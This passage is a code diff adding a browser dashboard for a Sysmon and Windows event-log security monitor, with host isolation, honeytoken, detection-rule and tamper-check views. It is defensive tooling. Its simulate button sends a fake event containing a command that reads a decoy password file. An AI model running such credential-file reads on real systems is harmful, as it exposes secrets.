@@ -1,0 +1,481 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Windows Event Log Analyzer and Real-Time Monitoring Using Sysmon</title>
+  <style>
+    :root {
+      --bg:#040914; --panel:#081224; --panel2:#0c1a33; --line:rgba(56,189,248,0.22);
+      --text:#e6f0ff; --muted:#8fa6c7; --cyan:#22d3ee; --blue:#3b82f6;
+      --green:#10b981; --amber:#f59e0b; --red:#ef4444; --purple:#a855f7;
+    }
+    * { box-sizing:border-box; }
+    html,body {
+      margin:0; padding:0 0 120px 0;
+      background:radial-gradient(circle at 15% 8%, #0d234d 0%, var(--bg) 56%);
+      color:var(--text); font-family:Inter,system-ui,-apple-system,Segoe UI,Roboto,sans-serif;
+      overflow-x:hidden;
+    }
+    .app { display:flex; min-height:100vh; }
+    .side {
+      width:252px; flex-shrink:0; padding:18px 14px;
+      background:linear-gradient(180deg,#061022,#040914);
+      border-right:1px solid rgba(148,163,184,0.15);
+      display:flex; flex-direction:column; justify-content:space-between; gap:14px;
+    }
+    .brand { display:flex; align-items:center; gap:10px; padding:4px 6px 14px; }
+    .logo {
+      width:42px; height:42px; border-radius:12px; display:grid; place-items:center;
+      background:linear-gradient(135deg,rgba(34,211,238,0.24),rgba(59,130,246,0.32));
+      border:1px solid rgba(34,211,238,0.5); color:#67e8f9; font-weight:800; font-size:13px;
+    }
+    .nav { display:flex; flex-direction:column; gap:4px; }
+    .nav button {
+      width:100%; padding:10px 12px; border-radius:10px; border:1px solid transparent;
+      background:transparent; color:#b9cbe6; font-size:12.5px; text-align:left; cursor:pointer;
+    }
+    .nav button:hover { background:rgba(59,130,246,0.14); color:#fff; }
+    .nav button.active {
+      background:linear-gradient(90deg,rgba(37,99,235,0.48),rgba(14,165,233,0.18));
+      border-color:rgba(96,165,250,0.48); color:#fff; font-weight:600;
+    }
+    .health {
+      padding:13px; border-radius:14px; text-align:center;
+      background:rgba(16,185,129,0.12); border:1px solid rgba(16,185,129,0.42);
+    }
+    .main { flex:1; min-width:0; padding:16px 20px; display:flex; flex-direction:column; gap:14px; }
+    .top {
+      display:flex; flex-wrap:wrap; gap:10px; align-items:center; justify-content:space-between;
+      background:rgba(8,18,36,0.9); border:1px solid rgba(148,163,184,0.16);
+      border-radius:14px; padding:10px 14px;
+    }
+    .search {
+      flex:1; min-width:220px; max-width:440px; padding:9px 12px; border-radius:10px;
+      background:#050d1c; border:1px solid rgba(148,163,184,0.22); color:var(--text); font-size:13px;
+    }
+    .btn {
+      padding:6px 11px; border-radius:8px; border:1px solid rgba(148,163,184,0.26);
+      background:#071226; color:var(--text); font-size:11.5px; font-weight:600; cursor:pointer;
+    }
+    .btn:hover { border-color:var(--cyan); }
+    .btn.active,.btn.primary { background:#2563eb; border-color:#60a5fa; color:#fff; }
+    .btn.ok { background:#065f46; border-color:#10b981; color:#ecfdf5; }
+    .btn.warn { background:#7f1d1d; border-color:#f87171; color:#fef2f2; }
+    .kpis { display:grid; grid-template-columns:repeat(5,minmax(150px,1fr)); gap:12px; }
+    @media (max-width:1200px) { .kpis { grid-template-columns:repeat(2,1fr); } }
+    .kpi {
+      border-radius:14px; padding:14px; cursor:pointer;
+      background:linear-gradient(145deg,var(--panel2),var(--panel));
+      border:1px solid rgba(148,163,184,0.2);
+    }
+    .kpi-v { font-size:24px; font-weight:800; font-variant-numeric:tabular-nums; margin-top:4px; }
+    .grid3 { display:grid; grid-template-columns:1.05fr 1.25fr 1.15fr; gap:14px; }
+    .grid2 { display:grid; grid-template-columns:1.25fr 1fr; gap:14px; }
+    @media (max-width:1180px) { .grid3,.grid2 { grid-template-columns:1fr; } }
+    .card {
+      background:linear-gradient(180deg,rgba(11,24,48,0.94),rgba(7,15,30,0.98));
+      border:1px solid rgba(148,163,184,0.16); border-radius:16px; padding:16px; min-width:0;
+    }
+    .card-h { display:flex; justify-content:space-between; align-items:center; gap:8px; margin-bottom:12px; }
+    .card-t { margin:0; font-size:14px; font-weight:700; }
+    .view { display:none !important; }
+    .view.active { display:flex !important; flex-direction:column; gap:14px; }
+    .donut {
+      width:136px; height:136px; border-radius:50%; display:grid; place-items:center; position:relative; flex-shrink:0;
+    }
+    .donut::after { content:""; width:102px; height:102px; border-radius:50%; background:#081326; }
+    .donut-txt { position:absolute; z-index:2; text-align:center; }
+    .bar { height:6px; border-radius:999px; background:rgba(148,163,184,0.16); overflow:hidden; }
+    .bar > i { display:block; height:100%; }
+    .tbl-wrap { width:100%; overflow-x:auto; }
+    table { width:100%; border-collapse:collapse; font-size:12px; }
+    th { text-align:left; color:var(--muted); padding:0 8px 8px; border-bottom:1px solid rgba(148,163,184,0.16); white-space:nowrap; }
+    td { padding:8px; border-bottom:1px solid rgba(148,163,184,0.09); white-space:nowrap; }
+    .item {
+      padding:10px 12px; border-radius:10px; background:#060e1d;
+      border:1px solid rgba(148,163,184,0.16); margin-bottom:8px; font-size:12px; cursor:pointer;
+      overflow-wrap:anywhere;
+    }
+    .item:hover { border-color:var(--cyan); }
+    .tag { display:inline-block; padding:2px 8px; border-radius:999px; font-size:11px; font-weight:700; }
+    .t-iso { background:rgba(239,68,68,0.2); color:#fca5a5; border:1px solid rgba(239,68,68,0.45); }
+    .t-ok  { background:rgba(16,185,129,0.2); color:#6ee7b7; border:1px solid rgba(16,185,129,0.45); }
+    pre {
+      margin:0; padding:12px; border-radius:10px; background:#050c19;
+      border:1px solid rgba(148,163,184,0.18); color:#7dd3fc; font-size:12px;
+      white-space:pre-wrap; overflow-wrap:anywhere; max-height:420px; overflow:auto;
+    }
+  
+    .trend-box { position: relative; }
+    .trend-tip {
+      position: absolute; top: 6px; left: 10px; z-index: 5; pointer-events: none;
+      background: rgba(5, 12, 25, 0.94); border: 1px solid rgba(56, 189, 248, 0.45);
+      border-radius: 8px; padding: 6px 9px; font-size: 11px; color: #e6f0ff;
+      display: none; white-space: nowrap;
+    }
+    .trend-meta {
+      display: flex; justify-content: space-between; align-items: center;
+      font-size: 11px; color: var(--muted); margin-top: 6px; gap: 8px; flex-wrap: wrap;
+    }
+    .tbl-wrap { max-height: 220px; overflow: auto; }
+
+      .side { position:sticky; top:0; height:100vh; }
+    .card,.kpi { transition:border-color .2s, transform .2s; }
+    .kpi:hover { transform:translateY(-2px); border-color:var(--cyan); }
+    #toast { display:none; position:fixed; right:20px; bottom:20px; z-index:20; padding:12px 16px; border-radius:10px; background:#0c1a33; border:1px solid var(--cyan); font-size:13px; }
+    @media (max-width:800px) { .app { flex-direction:column; } .side { position:static; width:100%; height:auto; } }
+  </style>
+</head>
+<body>
+<div id="toast"></div>
+<div class="app">
+  <aside class="side">
+    <div>
+      <div class="brand">
+        <div class="logo">SOC</div>
+        <div>
+          <div style="font-weight:800;font-size:15px;line-height:1.15;">Windows Event Log<br/>Sysmon Monitor</div>
+          <div style="font-size:11px;color:var(--muted);">War-Room v4.4.0</div>
+        </div>
+      </div>
+      <nav class="nav" id="nav">
+        <button class="active" data-tab="overview">Overview</button>
+        <button data-tab="endpoints">Endpoints &amp; Containment</button>
+        <button data-tab="honeytokens">Honeytokens &amp; Deception</button>
+        <button data-tab="drift">Behavioral Drift</button>
+        <button data-tab="events">Sysmon EID Inspector</button>
+        <button data-tab="lineage">Attack Story</button>
+        <button data-tab="blindspot">Blind-Spot Audit</button>
+        <button data-tab="sigma">Detection Rules</button>
+        <button data-tab="chain">SHA-256 Chain of Custody</button>
+        <button data-tab="testing">Detection Testing</button>
+      </nav>
+    </div>
+    <div>
+      <div class="health">
+        <div style="color:#34d399;font-weight:700;font-size:13px;" id="health">Connecting...</div>
+        <div style="font-size:11px;color:#a7f3d0;margin-top:3px;" id="api-mode">Mode: Local Telemetry Engine</div>
+      </div>
+      <div style="text-align:center;font-size:11px;color:#64748b;margin-top:10px;">Windows Event Log & Sysmon Monitor</div>
+    </div>
+  </aside>
+
+  <main class="main">
+    <header class="top">
+      <input class="search" id="q" placeholder="Search hosts, EIDs, Sigma, honeytokens... (Ctrl + K)" />
+      <div style="display:flex;flex-wrap:wrap;gap:8px;align-items:center;font-size:12px;">
+        <span style="color:#34d399;font-weight:600;">● Live</span>
+        <span id="clock" style="color:var(--muted);">--</span>
+        <button class="btn" id="sync-btn">Sync API</button>
+        <button class="btn warn" id="sim-honey">Simulate Honeytoken Attack</button>
+        <button class="btn ok" id="export-dossier">Export Report (PDF)</button>
+        <span style="background:#ef4444;color:#fff;padding:2px 8px;border-radius:999px;font-weight:700;" id="alert-badge">0</span>
+      </div>
+    </header>
+
+    <div class="kpis">
+      <div class="kpi" data-jump="endpoints"><div style="color:var(--muted);font-size:11px;">Monitored Endpoints</div><div class="kpi-v" id="k-hosts">3</div><div style="color:#34d399;font-size:11px;">Containment ready</div></div>
+      <div class="kpi" data-jump="honeytokens"><div style="color:var(--muted);font-size:11px;">Honeytoken Hits</div><div class="kpi-v" id="k-honey">2</div><div style="color:#fcd34d;font-size:11px;">Decoy files &amp; creds</div></div>
+      <div class="kpi" data-jump="drift"><div style="color:var(--muted);font-size:11px;">Behavioral Drift</div><div class="kpi-v" id="k-drift">1</div><div style="color:#fca5a5;font-size:11px;">Hosts with rising risk</div></div>
+      <div class="kpi" data-jump="sigma"><div style="color:var(--muted);font-size:11px;">Rules Triggered</div><div class="kpi-v" id="k-sigma">5</div><div style="color:#93c5fd;font-size:11px;">MITRE ATT&amp;CK mapped</div></div>
+      <div class="kpi" data-jump="chain"><div style="color:var(--muted);font-size:11px;">Forensic Chain</div><div class="kpi-v" id="k-chain" style="color:#34d399;">--</div><div style="color:#a7f3d0;font-size:11px;">SHA-256 custody</div></div>
+    </div>
+
+    <section class="view active" id="view-overview">
+      <div class="grid3">
+        <div class="card">
+          <div class="card-h"><h2 class="card-t">Security Threat Score</h2><span class="btn" id="win-lbl">Last 24h</span></div>
+          <div style="display:flex;align-items:center;gap:16px;flex-wrap:wrap;">
+            <div class="donut" id="donut" style="background:conic-gradient(#10b981 0 94.7%,#f59e0b 94.7% 97.8%,#ef4444 97.8% 100%);">
+              <div class="donut-txt"><div style="font-size:21px;font-weight:800;color:#34d399;" id="score-v">94.7%</div><div style="font-size:10px;color:var(--muted);" id="score-label">Healthy</div></div>
+            </div>
+            <div id="legend" style="flex:1;min-width:120px;"></div>
+          </div>
+        </div>
+        <div class="card trend-box">
+          <div class="card-h"><h2 class="card-t">Telemetry Trend</h2><div id="ranges" style="display:flex;gap:4px;"><button class="btn" data-r="1h">1h</button><button class="btn" data-r="24h">24h</button><button class="btn" data-r="7d">7d</button><button class="btn active" data-r="all">All</button></div></div>
+          <div class="trend-tip" id="trend-tip"></div>
+          <svg id="trend" viewBox="0 0 420 165" style="width:100%;height:165px;">
+            <g id="trend-grid" stroke="rgba(148,163,184,0.12)" stroke-width="1"></g>
+            <path id="trend-a" fill="rgba(56,189,248,0.22)"></path>
+            <polyline id="trend-l" fill="none" stroke="#38bdf8" stroke-width="2.5"></polyline>
+            <polyline id="trend-th" fill="none" stroke="#ef4444" stroke-width="1.8"></polyline>
+            <g id="trend-dots"></g>
+          </svg>
+          <div class="trend-meta">
+            <span id="trend-summary">● Events &nbsp; <span style="color:#f87171;">● Alerts</span></span>
+            <span id="trend-peak">Hover/click a bucket</span>
+          </div>
+        </div>
+        <div class="card">
+          <div class="card-h"><h2 class="card-t">Top Attack Vectors</h2><button class="btn" data-jump="sigma">Rules →</button></div>
+          <div id="top-vec"></div>
+        </div>
+      </div>
+
+      <div class="grid2">
+        <div class="card">
+          <div class="card-h"><h2 class="card-t">Fleet Containment Snapshot</h2><button class="btn" data-jump="endpoints">Manage →</button></div>
+          <div id="overview-hosts"></div>
+        </div>
+        <div class="card">
+          <div class="card-h"><h2 class="card-t">Live Forensic &amp; Honeytoken Stream</h2><button class="btn" data-jump="events">All EIDs →</button></div>
+          <div class="tbl-wrap"><table><thead><tr><th>Time</th><th>Host</th><th>Signal</th><th>State</th></tr></thead><tbody id="stream-tbody"></tbody></table></div>
+        </div>
+      </div>
+    </section>
+
+    <section class="view" id="view-endpoints">
+      <div class="grid2">
+        <div class="card"><div class="card-h"><h2 class="card-t">Endpoint Fleet &amp; Automated Containment</h2></div><div id="hosts-list"></div></div>
+        <div class="card"><div class="card-h"><h2 class="card-t">Endpoint Telemetry JSON</h2></div><pre id="hosts-json"></pre></div>
+      </div>
+    </section>
+
+    <section class="view" id="view-honeytokens">
+      <div class="grid2">
+        <div class="card"><div class="card-h"><h2 class="card-t">Deception Traps &amp; Honeytokens</h2></div><div id="honey-list"></div></div>
+        <div class="card"><div class="card-h"><h2 class="card-t">Tripwire Payload</h2></div><pre id="honey-json"></pre></div>
+      </div>
+    </section>
+
+    <section class="view" id="view-drift">
+      <div class="grid2">
+        <div class="card"><div class="card-h"><h2 class="card-t">Behavioral Drift Signals</h2></div><div id="drift-list"></div></div>
+        <div class="card"><div class="card-h"><h2 class="card-t">Baseline Delta JSON</h2></div><pre id="drift-json"></pre></div>
+      </div>
+    </section>
+
+    <section class="view" id="view-events">
+      <div class="grid2">
+        <div class="card"><div class="card-h"><h2 class="card-t">Sysmon Event ID Inspector</h2><div id="eid-filters" style="display:flex;gap:4px;flex-wrap:wrap;"></div></div><div id="eid-list"></div></div>
+        <div class="card"><div class="card-h"><h2 class="card-t">Why was this flagged?</h2></div><div id="why" style="font-size:12px;line-height:1.7;margin-bottom:12px;overflow-wrap:anywhere;"></div><pre id="eid-json"></pre></div>
+      </div>
+    </section>
+
+    <section class="view" id="view-lineage">
+      <div class="grid2">
+        <div class="card"><div class="card-h"><h2 class="card-t">Attack Story per Host</h2></div><div id="lineage-list"></div></div>
+        <div class="card"><div class="card-h"><h2 class="card-t">Story Details</h2></div><pre id="lineage-json"></pre></div>
+      </div>
+    </section>
+
+    <section class="view" id="view-blindspot">
+      <div class="grid2">
+        <div class="card"><div class="card-h"><h2 class="card-t">Event Coverage Audit</h2></div><div id="blind-list"></div></div>
+        <div class="card"><div class="card-h"><h2 class="card-t">Audit JSON</h2></div><pre id="blind-json"></pre></div>
+      </div>
+    </section>
+
+    <section class="view" id="view-sigma">
+      <div class="grid2">
+        <div class="card"><div class="card-h"><h2 class="card-t">Detection Rule Hits</h2><button class="btn primary" id="re-eval">Refresh</button></div><div id="sigma-list"></div></div>
+        <div class="card"><div class="card-h"><h2 class="card-t">Rule JSON</h2></div><pre id="sigma-json"></pre></div>
+      </div>
+    </section>
+
+    <section class="view" id="view-chain">
+      <div class="grid2">
+        <div class="card">
+          <div class="card-h">
+            <h2 class="card-t">SHA-256 Chain-of-Custody</h2>
+            <div style="display:flex;gap:6px;"><button class="btn ok" id="verify-btn">Verify</button><button class="btn warn" id="tamper-btn">Simulate Tamper</button></div>
+          </div>
+          <div id="chain-msg" style="font-size:12px;color:#34d399;margin-bottom:8px;">Ready</div>
+          <div id="chain-list"></div>
+        </div>
+        <div class="card"><div class="card-h"><h2 class="card-t">Block JSON</h2></div><pre id="chain-json"></pre></div>
+      </div>
+    </section>
+    <section class="view" id="view-testing">
+      <div class="card">
+        <div class="card-h"><h2 class="card-t">Detection Rule Testing (recorded test run, not live data)</h2></div>
+        <div id="test-summary" style="font-size:13px;margin-bottom:12px;"></div>
+        <div style="overflow-x:auto;"><table><thead><tr><th>Type</th><th>Command</th><th>Severity</th><th>MITRE</th><th>Result</th></tr></thead><tbody id="test-body"></tbody></table></div>
+      </div>
+    </section>
+  </main>
+</div>
+
+<script>
+(function(){
+const API = window.SOC_API_BASE || "https://web-production-80354c37.up.railway.app";
+const $ = id => document.getElementById(id);
+const esc = v => String(v ?? "").replace(/[&<>"']/g, c => `&#${c.charCodeAt(0)};`);
+const S = { ev:[], hosts:[], q:"", eid:"ALL", range:"all", sel:{}, online:false, verify:null };
+const HOUR = 36e5, RANGES = { "1h":HOUR, "24h":24*HOUR, "7d":168*HOUR, all:Infinity };
+const bad = e => e.severity === "HIGH" || e.severity === "CRITICAL";
+const color = s => ({CRITICAL:"#ef4444",HIGH:"#f59e0b",MEDIUM:"#38bdf8"}[s] || "#10b981");
+const chip = s => `<span class="tag" style="color:${color(s)};border:1px solid ${color(s)};">${esc(s)}</span>`;
+const count = (list, f) => list.reduce((m,x) => (m[f(x)] = (m[f(x)]||0)+1, m), {});
+const bar = (label, n, max, c) => `<div style="margin-bottom:9px;font-size:12px;"><div style="display:flex;justify-content:space-between;gap:8px;"><span>${esc(label)}</span><b>${n}</b></div><div class="bar"><i style="width:${max ? n/max*100 : 0}%;background:${c};"></i></div></div>`;
+const empty = t => `<div class="item">${t}</div>`;
+
+async function call(path, opt) {
+  const r = await fetch(API + path, Object.assign({ signal: AbortSignal.timeout(10000) }, opt));
+  if (!r.ok) throw new Error("HTTP " + r.status);
+  return r.json();
+}
+function toast(msg) {
+  const t = $("toast"); t.textContent = msg; t.style.display = "block";
+  clearTimeout(toast.t); toast.t = setTimeout(() => t.style.display = "none", 3500);
+}
+// newest event anchors the time window
+function windowed() {
+  const newest = Math.max(0, ...S.ev.map(e => Date.parse(e.timestamp) || 0));
+  return S.range === "all" ? S.ev : S.ev.filter(e => newest - Date.parse(e.timestamp) <= RANGES[S.range]);
+}
+function rows(id, pre, list, fmt, onPick) {
+  const el = $(id), shown = list.filter(x => !S.q || JSON.stringify(x).toLowerCase().includes(S.q));
+  el.innerHTML = shown.map(x => `<div class="item">${fmt(x)}</div>`).join("") || empty(S.online ? "No records" : "Waiting for API");
+  const key = x => String(x.id ?? x.host ?? x.name);
+  const show = x => { $(pre).textContent = x ? JSON.stringify(x,null,2) : ""; if (onPick) onPick(x); };
+  el.querySelectorAll(".item").forEach((row,i) => { if (shown[i]) row.onclick = () => { S.sel[pre] = key(shown[i]); show(shown[i]); }; });
+  show(shown.find(x => key(x) === S.sel[pre]) || shown[0]);
+}
+function why(e) {
+  if (!e) { $("why").innerHTML = ""; return; }
+  const r = e.risk || { process_cmd_risk_score:0, risk_indicators:[] };
+  $("why").innerHTML = `<div>${chip(e.severity)} <b>Rule:</b> ${esc(e.rule_id)}</div>
+    <div><b>MITRE ATT&amp;CK:</b> ${e.technique ? `${esc(e.technique)} ${esc(e.technique_name)} (${esc(e.tactic)})` : "No rule matched"}</div>
+    <div><b>ML verdict:</b> ${esc(e.ml_verdict)} (${Math.round((e.ml_confidence||0)*100)}%)</div>
+    <div><b>Command risk score:</b> ${Number(r.process_cmd_risk_score)}/100</div>
+    <div class="bar"><i style="width:${Number(r.process_cmd_risk_score)}%;background:#f59e0b;"></i></div>
+    <ul style="margin:6px 0;padding-left:18px;">${r.risk_indicators.map(x => `<li>${esc(x)}</li>`).join("") || "<li>No suspicious command indicators</li>"}</ul>`;
+}
+function trend(list) {
+  const times = list.map(e => Date.parse(e.timestamp)).filter(Boolean);
+  const lo = Math.min(...times), hi = Math.max(...times), all = Array(7).fill(0), hot = Array(7).fill(0);
+  list.forEach(e => { const t = Date.parse(e.timestamp); if (!t) return; const i = Math.min(6, Math.floor((t-lo)/((hi-lo)||1)*7)); all[i]++; if (bad(e)) hot[i]++; });
+  const max = Math.max(1, ...all), x = i => 26 + i*61.6, y = v => 146 - v/max*116;
+  const pts = a => a.map((v,i) => `${x(i)},${y(v).toFixed(1)}`).join(" ");
+  $("trend-grid").innerHTML = [30,68,108,146].map(v => `<line x1="22" y1="${v}" x2="402" y2="${v}"/>`).join("");
+  $("trend-l").setAttribute("points", pts(all)); $("trend-th").setAttribute("points", pts(hot));
+  $("trend-a").setAttribute("d", `M26,146 L${pts(all).split(" ").join(" L")} L${x(6)},146 Z`);
+  $("trend-dots").innerHTML = all.map((v,i) => `<circle cx="${x(i)}" cy="${y(v)}" r="4.5" fill="#38bdf8"><title>Events: ${v}, High/Critical: ${hot[i]}</title></circle>`).join("");
+  $("trend-peak").textContent = `Peak bucket: ${Math.max(0, ...all)} events`;
+}
+function render() {
+  const list = windowed(), n = list.length;
+  const crit = list.filter(e => e.severity === "CRITICAL").length, high = list.filter(e => e.severity === "HIGH").length;
+  const pct = v => n ? +(v/n*100).toFixed(1) : 0;
+  const safe = n ? pct(n-crit-high) : 0;
+  $("score-v").textContent = n ? safe + "%" : "--";
+  $("score-label").textContent = "Normal events";
+  $("donut").style.background = `conic-gradient(#10b981 0 ${safe}%,#f59e0b ${safe}% ${safe+pct(high)}%,#ef4444 ${safe+pct(high)}% 100%)`;
+  $("legend").innerHTML = [["Normal",n-crit-high,"#10b981"],["High",high,"#f59e0b"],["Critical",crit,"#ef4444"]].map(a => bar(a[0],a[1],n,a[2])).join("");
+  $("win-lbl").textContent = S.range === "all" ? "Latest 500" : "Last " + S.range;
+  trend(list);
+
+  const rules = Object.values(list.filter(e => e.rule_id !== "RULE-NONE").reduce((m,e) => { const r = m[e.rule_id] ||= { id:e.rule_id, name:e.technique_name, mitre:e.technique, hits:0, example:e.command_line }; r.hits++; return m; }, {})).sort((a,b) => b.hits-a.hits);
+  $("top-vec").innerHTML = rules.slice(0,4).map(r => bar(`${r.mitre} ${r.name}`, r.hits, rules[0].hits, "#ef4444")).join("") || empty("No detections");
+
+  const traps = list.filter(e => e.rule_id === "RULE-DECEPTION-001");
+  const groups = Object.entries(list.reduce((m,e) => ((m[e.hostname] ||= []).push(e), m), {}));
+  // API returns newest first
+  const drift = groups.map(([host,a]) => {
+    const rate = b => b.length ? Math.round(b.filter(bad).length/b.length*100) : 0;
+    const recent = a.slice(0,10), older = a.slice(10);
+    return { host, recent_high_risk_percent:rate(recent), earlier_high_risk_percent:older.length ? rate(older) : null, delta: older.length ? rate(recent)-rate(older) : null };
+  });
+  const stories = groups.map(([host,a]) => ({ host, steps: a.slice().reverse().filter(e => e.tactic).filter((e,i,s) => !i || e.tactic !== s[i-1].tactic).slice(-6).map(e => ({ time:e.timestamp, tactic:e.tactic, technique:e.technique, command:e.command_line })) }));
+  const seen = count(list, e => e.event_id);
+  const coverage = [[4624,"Successful logon"],[4625,"Failed logon"],[4688,"Process created"],[4720,"User created"],[1102,"Audit log cleared"],[7045,"Service installed"],[1,"Sysmon process create"],[3,"Sysmon network connection"],[11,"Sysmon file create"]]
+    .map(([id,name]) => ({ id, name, events:seen[id]||0, status: seen[id] ? "SEEN" : id < 100 ? "NOT COLLECTED (Sysmon planned)" : "NO EVENTS YET" }));
+
+  $("k-hosts").textContent = S.hosts.length;
+  $("k-honey").textContent = traps.length;
+  $("k-drift").textContent = drift.filter(d => d.delta > 0).length;
+  $("k-sigma").textContent = rules.length;
+  $("alert-badge").textContent = crit;
+
+  const hostRow = h => `<b>${esc(h.hostname)}</b> · ${esc(h.ip_address)} <span class="tag ${h.status === "ISOLATED" ? "t-iso" : "t-ok"}">${h.status === "ISOLATED" ? "ISOLATED" : "ONLINE"}</span>`;
+  $("overview-hosts").innerHTML = S.hosts.slice(0,6).map(h => `<div class="item">${hostRow(h)}</div>`).join("") || empty("No endpoints");
+  $("stream-tbody").innerHTML = list.slice(0,8).map(e => `<tr><td>${esc(String(e.timestamp).slice(11,19))}</td><td>${esc(e.hostname)}</td><td>[EID ${esc(e.event_id)}] ${esc(String(e.command_line).slice(0,40))}</td><td>${chip(e.severity)}</td></tr>`).join("");
+
+  rows("hosts-list","hosts-json",S.hosts, h => `${hostRow(h)} <button class="btn" data-iso="${esc(h.hostname)}" style="float:right;">${h.status === "ISOLATED" ? "Release" : "Isolate"}</button>`);
+  document.querySelectorAll("[data-iso]").forEach(b => b.onclick = async ev => {
+    ev.stopPropagation(); b.disabled = true;
+    try { const r = await call(`/api/v1/agents/${encodeURIComponent(b.dataset.iso)}/isolate`, {method:"POST"}); toast(`${r.hostname}: ${r.status} (simulated containment)`); await sync(); }
+    catch (err) { toast("Failed: " + err.message); b.disabled = false; }
+  });
+  rows("honey-list","honey-json",traps, e => `${chip(e.severity)} <b>${esc(e.hostname)}</b> ${esc(e.command_line)}`);
+  rows("drift-list","drift-json",drift, d => `<b>${esc(d.host)}</b> high-risk in last 10 events: ${d.recent_high_risk_percent}% ${d.delta === null ? "(not enough history)" : `(change ${d.delta > 0 ? "+" : ""}${d.delta})`}`);
+  const ids = ["ALL", ...Object.keys(seen)];
+  $("eid-filters").innerHTML = ids.map(k => `<button class="btn ${S.eid === k ? "active" : ""}" data-e="${esc(k)}">${esc(k)}</button>`).join("");
+  document.querySelectorAll("#eid-filters button").forEach(b => b.onclick = () => { S.eid = b.dataset.e; render(); });
+  rows("eid-list","eid-json",list.filter(e => S.eid === "ALL" || String(e.event_id) === S.eid).slice(0,60), e => `${chip(e.severity)} <b>[EID ${esc(e.event_id)}]</b> ${esc(e.hostname)} — ${esc(String(e.command_line).slice(0,110))}${String(e.command_line).length > 110 ? "…" : ""}`, why);
+  rows("lineage-list","lineage-json",stories, s => `<b>${esc(s.host)}</b><br/>${s.steps.map(x => esc(x.tactic)).join(" → ") || "No rule matched for this host"}`);
+  rows("blind-list","blind-json",coverage, c => `<b>[EID ${c.id}]</b> ${c.name}: <b style="color:${c.events ? "#34d399" : "#fbbf24"};">${c.status}</b>`);
+  rows("sigma-list","sigma-json",rules, r => `<b>${esc(r.id)}</b> ${esc(r.name)} (${esc(r.mitre)}) — <b>${r.hits} hits</b>`);
+  rows("chain-list","chain-json",S.hosts, h => `<b>${esc(h.hostname)}</b><br/>Click to select, then press Verify`);
+}
+async function sync() {
+  try {
+    const [ev, hosts] = await Promise.all([call("/api/v1/alerts?limit=500"), call("/api/v1/agents")]);
+    S.ev = ev; S.hosts = hosts; S.online = true;
+  } catch (err) { console.error(err); S.online = false; }
+  $("api-mode").textContent = S.online ? "Mode: Railway API Live" : "Mode: API offline";
+  $("health").textContent = S.online ? "Backend Connected" : "Backend Unreachable";
+  render();
+}
+async function verify(tamper) {
+  const host = S.sel["chain-json"] || (S.hosts[0] && S.hosts[0].hostname);
+  if (!host) return toast("No host available");
+  $("chain-msg").textContent = "Checking...";
+  try {
+    const r = (await call(`/api/v1/forensics/verify-tamper/${encodeURIComponent(host)}${tamper ? "?mutate_index=0" : ""}`)).tamper_verification;
+    $("chain-msg").textContent = `${host}: ${r.chain_status}, ${r.total_events_verified} events${tamper ? " (simulated tamper)" : ""}`;
+    $("chain-msg").style.color = r.tamper_detected ? "#f87171" : "#34d399";
+    $("k-chain").textContent = r.tamper_detected ? "TAMPERED" : "VERIFIED";
+    $("k-chain").style.color = r.tamper_detected ? "#f87171" : "#34d399";
+    $("chain-json").textContent = JSON.stringify(r,null,2);
+  } catch (err) { $("chain-msg").textContent = "Verify failed: " + err.message; }
+}
+function openTab(t) {
+  document.querySelectorAll("#nav button").forEach(b => b.classList.toggle("active", b.dataset.tab === t));
+  document.querySelectorAll(".view").forEach(v => v.classList.toggle("active", v.id === "view-" + t));
+  window.scrollTo(0,0);
+}
+document.querySelectorAll("#nav button").forEach(b => b.onclick = () => openTab(b.dataset.tab));
+document.querySelectorAll("[data-jump]").forEach(b => b.onclick = () => openTab(b.dataset.jump));
+document.querySelectorAll("#ranges button").forEach(b => b.onclick = () => {
+  S.range = b.dataset.r; document.querySelectorAll("#ranges button").forEach(x => x.classList.toggle("active", x === b)); render();
+});
+$("q").oninput = () => { S.q = $("q").value.trim().toLowerCase(); render(); };
+window.addEventListener("keydown", e => { if ((e.ctrlKey||e.metaKey) && e.key.toLowerCase() === "k") { e.preventDefault(); $("q").focus(); } });
+$("sync-btn").onclick = $("re-eval").onclick = async () => { await sync(); toast(S.online ? "Data refreshed" : "API offline"); };
+$("verify-btn").onclick = () => verify(false);
+$("tamper-btn").onclick = () => verify(true);
+$("sim-honey").onclick = async () => {
+  try {
+    const r = await call("/api/v1/telemetry", { method:"POST", headers:{"Content-Type":"application/json"}, body:JSON.stringify({
+      timestamp:new Date().toISOString().slice(0,19), hostname:"WIN11-HONEY-HOST", event_id:4688, event_desc:"Simulated honeytoken access",
+      process_path:"C:\\Windows\\System32\\cmd.exe", command_line:"cmd.exe /c type C:\\Users\\Public\\decoy_passwords.txt",
+      source_ip:"192.168.1.50", cpu_usage:20, ram_usage:40 }) });
+    toast(`Honeytoken detected: ${r.severity}`); await sync(); openTab("honeytokens");
+  } catch (err) { toast("Failed: " + err.message); }
+};
+$("export-dossier").onclick = () => {
+  const w = window.open("", "_blank");
+  if (!w) return toast("Allow pop-ups to export");
+  const list = windowed();
+  w.document.write(`<title>SOC Incident Report</title><style>body{font:12px sans-serif;margin:24px}table{width:100%;border-collapse:collapse}td,th{border:1px solid #999;padding:4px;text-align:left;word-break:break-all}</style>
+    <h2>Windows Event Log Analyzer: Incident Report</h2><p>Generated ${esc(new Date().toLocaleString())} · ${list.length} events · ${list.filter(bad).length} high or critical</p>
+    <table><tr><th>Time</th><th>Host</th><th>EID</th><th>Severity</th><th>MITRE</th><th>Command</th></tr>${list.filter(bad).slice(0,100).map(e => `<tr>${[e.timestamp,e.hostname,e.event_id,e.severity,e.technique,e.command_line].map(v => `<td>${esc(v)}</td>`).join("")}</tr>`).join("")}</table>`);
+  w.document.close(); w.print();
+};
+// output of detection_test.py
